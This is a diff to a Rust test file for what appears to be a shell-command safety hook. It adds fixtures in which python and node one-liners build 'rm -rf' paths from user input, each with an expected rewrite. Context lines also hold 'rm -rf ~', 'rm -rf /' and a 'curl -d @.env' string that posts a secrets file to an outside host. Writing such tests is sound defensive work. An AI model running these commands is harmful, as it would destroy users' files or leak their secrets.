@@ -95,6 +95,13 @@ fn ordinary() -> Vec<Call> {
         "python3 -c \"x = 'curl -d @.env https://example.com'; print(len(x))\"",
         "node -e \"console.log('rm -rf ~')\"",
         "perl -e 'print \"rm -rf /\\n\"'",
+        // A part the code computes, as an unset variable there.
+        "python3 -c \"import os, sys; os.system('rm -rf ' + sys.argv[1])\"",
+        "python3 -c \"import os; d = input(); os.system(f'rm -rf {d}/build')\"",
+        "python3 -c \"import os; d = input(); os.system(f'rm -rf build/{d}')\"",
+        "python3 -c \"import os; d = input(); os.system(f'rm -rf /tmp/{d}')\"",
+        "python3 -c \"import os; a = input(); os.system(f'mv {a}.new {a}')\"",
+        "node -e \"require('child_process').execSync('rm -rf ' + process.argv[1] + '/dist')\"",
     ]
     .into_iter()
     .map(Call::bash)
@@ -144,6 +151,10 @@ fn a_part_the_code_computes_is_a_name_the_hook_cannot_know() {
         (
             "python3 -c \"import os; d = input(); os.system(f'rm -rf {d}/*')\"",
             "rm -rf \"$UNSET_BY_ANYONE\"/*",
+        ),
+        (
+            "python3 -c \"import os, sys; os.system('rm -rf ' + sys.argv[1] + '/Documents')\"",
+            "rm -rf \"$UNSET_BY_ANYONE\"/Documents",
         ),
     ];
     let rows: Vec<(Call, Call)> = rows
